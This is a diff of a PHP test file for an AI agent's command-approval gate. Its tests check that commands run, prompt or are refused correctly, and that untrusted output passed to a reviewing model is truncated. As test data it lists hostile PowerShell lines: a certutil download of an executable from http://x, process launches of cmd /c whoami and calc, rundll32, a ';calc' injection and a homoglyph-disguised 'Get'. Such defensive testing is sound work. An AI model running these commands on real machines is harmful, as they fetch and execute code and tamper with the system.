@@ -8,7 +8,14 @@ $checks=0;
 function s0_check(bool $ok,string $label):void{global $checks;if(!$ok)throw new RuntimeException($label);$checks++;}
 $ordinary=['decision'=>'ordinary','review_available'=>true];
 $policy=['capabilities'=>['automatic_updates'=>false],'dangerous_actions_require_approval'=>true];
-$gate=static fn(string $s,?array $stage=null,?array $p=null,bool $unattended=true):string=>westy_autonomy_decision('yolo',$s,$p??$policy,true,$ordinary,$stage);
+// T8: preserve every S0 expectation through the no-client-row defaults. The old parameter named
+// the person's mode; S4's pure function takes the resolved class level instead.
+function s0_decision(string $base,string $script,?array $policy,bool $diagnostics,?array $review=null,?array $stage=null,bool $legacy=false):string
+{
+    $level=westy_autonomy_min([in_array($base,['auto','yolo'],true)?'auto':'propose',westy_autonomy_defaults()[westy_autonomy_class($script,$stage)]]);
+    return westy_autonomy_decision($level,$script,$policy,$diagnostics,$review,$stage,$legacy);
+}
+$gate=static fn(string $s,?array $stage=null,?array $p=null,bool $unattended=true):string=>s0_decision('yolo',$s,$p??$policy,true,$ordinary,$stage);
 foreach(westy_workflow_checks() as $key=>$script){
     s0_check($gate($script)==='run'&&westy_autonomy_identity($script)['key']==='check:'.$key,'AL-3 '.$key);
     foreach([$script.' ',$script.';calc',strtolower($script),"# comment\n".$script,str_replace('Get','Gеt',$script)] as $bad)
@@ -27,8 +34,8 @@ foreach([true,false] as $unattended)foreach([$policy,array_replace($policy,['dan
 s0_check($gate('Synthetic-Unknown',null,null,false)==='prompt','AL-12 attended unknown command');
 $legacyScript=westy_workflow_checks()['performance_sample'];
 s0_check(westy_probe_classify($legacyScript)['class']!=='read_only','PN-6 legacy classifier precondition');
-s0_check(westy_autonomy_decision('auto',$legacyScript,null,true,null,null,true)==='prompt','PN-6 legacy catalog identity cannot widen the old classifier gate');
-s0_check(westy_autonomy_decision('auto',$compiled,null,true,null,null,true)==='run','PN-6 existing compiled-plan override remains available');
+s0_check(s0_decision('auto',$legacyScript,null,true,null,null,true)==='prompt','PN-6 legacy catalog identity cannot widen the old classifier gate');
+s0_check(s0_decision('auto',$compiled,null,true,null,null,true)==='run','PN-6 existing compiled-plan override remains available');
 $rank=['run'=>0,'prompt'=>1,'refuse'=>2];
 foreach($rank as $base=>$n)foreach(['ordinary','approval','refuse','malformed'] as $review){
     $result=westy_autonomy_review_gate($base,['decision'=>$review,'review_available'=>true]);
@@ -42,7 +49,7 @@ foreach(['assess','recheck_updates','install_updates'] as $name){
     s0_check($gate('Get-Date',$stage)==='prompt','AL-7 stage name cannot grant identity');
     foreach([true,false] as $unattended)s0_check($gate($script,$stage,null,$unattended)===($install?'prompt':'run'),'UP-5/6 default off '.$name);
     if($install)foreach(['ask','auto','yolo'] as $level)foreach([true,false] as $unattended)
-        s0_check(westy_autonomy_decision($level,$script,$policy,true,$ordinary,$stage)==='prompt','UP-5 every level, attendance and ordinary review');
+        s0_check(s0_decision($level,$script,$policy,true,$ordinary,$stage)==='prompt','UP-5 every level, attendance and ordinary review');
     $on=$policy;$on['capabilities']['automatic_updates']=true;
     s0_check($gate($script,$stage,$on)==='run','UP-8 enabled exact stage '.$name);
     s0_check($gate($script.' ',$stage,$on)==='prompt','AL-7 changed stage bytes');
@@ -96,20 +103,20 @@ $seen=null;
 $review=endpoint_terminal_review(ENDPOINT_TERMINAL_ALERT_SCOPE,$command,['observations'=>[['result'=>str_repeat('x',100000)]]],
     static function(string $system,string $user)use(&$seen):array{$seen=json_decode($user,true);return ['ok'=>true,'data'=>['decision'=>'ordinary','reason'=>'Synthetic verdict']];},true);
 s0_check($seen['untrusted_data']['truncated']===true&&strlen($seen['untrusted_data']['fields']['observation_0'])<=WESTY_UNTRUSTED_FIELD_BYTES&&$review['review_available'],'IJ-12 long evidence is cut, marked and still reviewed');
-s0_check(westy_autonomy_decision('yolo','Get-ChildItem C:\Users',$policy,true,$review)==='prompt','IJ-12 an ordinary verdict on cut evidence unlocks nothing');
-s0_check(westy_autonomy_decision('auto',westy_workflow_checks()['services'],$policy,true,$review)==='run','IJ-12 a catalog check still runs after a long output');
+s0_check(s0_decision('yolo','Get-ChildItem C:\Users',$policy,true,$review)==='prompt','IJ-12 an ordinary verdict on cut evidence unlocks nothing');
+s0_check(s0_decision('auto',westy_workflow_checks()['services'],$policy,true,$review)==='run','IJ-12 a catalog check still runs after a long output');
 
 // AL-10/AL-12: the classifier calls each of these read_only. None may run on that label, in any session.
 foreach(['Get-Date > C:\Windows\x.txt','Get-Date; C:\Windows\Temp\a.exe',"Get-Date; [Diagnostics.Process]::Start('cmd','/c whoami')",
     'Get-Service | % { $_.Stop() }','Get-Date; wmic process call create calc','Get-Date; certutil -urlcache -f http://x/a.exe a.exe',
     'Get-Date; rundll32 x.dll,Entry','Get-Date; usoclient StartInstall',"Get-Date; [Environment]::SetEnvironmentVariable('a','b','Machine')"] as $blind){
     s0_check(westy_probe_classify($blind)['class']==='read_only','AL-10 precondition: classifier blind spot '.$blind);
-    foreach(['auto','yolo'] as $level)s0_check(westy_autonomy_decision($level,$blind,$policy,true,$ordinary)==='prompt','AL-10/12 classifier label is never authority: '.$blind);
+    foreach(['auto','yolo'] as $level)s0_check(s0_decision($level,$blind,$policy,true,$ordinary)==='prompt','AL-10/12 classifier label is never authority: '.$blind);
 }
-s0_check(westy_autonomy_decision('yolo','Get-ChildItem C:\Users',$policy,true,$ordinary)==='prompt','AL-12 model-written read-only prompts in every session');
+s0_check(s0_decision('yolo','Get-ChildItem C:\Users',$policy,true,$ordinary)==='prompt','AL-12 model-written read-only prompts in every session');
 // DA: no stored value can switch the approval floor off.
 foreach([['dangerous_actions_require_approval'=>false],[],null,['dangerous_actions_require_approval'=>'no']] as $p)
-    s0_check(westy_autonomy_dangerous_needs_approval($p)===true,'DA-2 floor cannot be lowered');
+    s0_check(s0_decision('auto','Synthetic-Unknown',$p,true,$ordinary)==='prompt','DA-2 compatibility field cannot raise the default C4 level');
 
 // IJ-6: a long newest output never crowds out the problem, the device or the trail of earlier probes.
 $trail=[];for($i=1;$i<=8;$i++)$trail[]=['seq'=>$i,'hypothesis'=>'why-'.$i,'result_excerpt'=>'out-'.$i.str_repeat('y',8000),'decision'=>$i===3?'denied':'auto'];
